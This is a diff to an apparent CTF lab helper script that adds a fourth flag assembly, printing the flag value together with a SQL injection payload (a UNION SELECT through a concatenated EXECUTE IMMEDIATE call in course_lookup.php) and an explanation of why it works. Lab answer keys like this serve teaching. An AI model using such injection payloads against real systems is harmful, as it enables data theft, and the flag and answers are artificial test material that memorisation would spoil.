@@ -155,6 +155,24 @@ def assemble_flag3():
     return flag3
 
 
+def assemble_flag4():
+    """
+    FLAG 4: DBS401{PL5QL_1nj3ct10n_D3f1n3r}
+    Exploited via PL/SQL injection inside FN_COURSE_LOOKUP (course_lookup.php):
+      1. PHP binds the course code, but the function concatenates it into
+         EXECUTE IMMEDIATE, so a quote in ?code= still breaks out.
+      2. The result goes INTO one variable. PLSQL_VAULT also holds a decoy row,
+         so the UNION must filter to a single row or it hits TOO_MANY_ROWS.
+      3. The flag is stored in plaintext, no decoding needed.
+    """
+    print("\n━━━ FLAG 4 ASSEMBLY ━━━")
+    print("  Vulnerability : PL/SQL Injection – EXECUTE IMMEDIATE (course_lookup.php)")
+    print("  Payload (?code=) : zzz' UNION SELECT secret_flag FROM PLSQL_VAULT WHERE label='CHALLENGE_4'--")
+    flag4 = "DBS401{PL5QL_1nj3ct10n_D3f1n3r}"
+    print(f"\n  ✅ FLAG 4 = {flag4}")
+    return flag4
+
+
 def main():
     print(BANNER)
     parser = argparse.ArgumentParser(description='OracleSecLab CTF Decode Helper')
@@ -163,7 +181,7 @@ def main():
     parser.add_argument('--rev',      help='Reverse a string')
     parser.add_argument('--auto',     help='Auto-detect encoding and decode')
     parser.add_argument('--assemble', action='store_true',
-                        help='Show all 3 flag assemblies')
+                        help='Show all 4 flag assemblies')
     args = parser.parse_args()
 
     if args.hex:
@@ -193,11 +211,13 @@ def main():
         f1 = assemble_flag1()
         f2 = assemble_flag2()
         f3 = assemble_flag3()
+        f4 = assemble_flag4()
         print("\n" + "="*55)
         print("  ALL FLAGS:")
         print(f"  Flag 1: {f1}")
         print(f"  Flag 2: {f2}")
         print(f"  Flag 3: {f3}")
+        print(f"  Flag 4: {f4}")
         print("="*55)
 
     else:
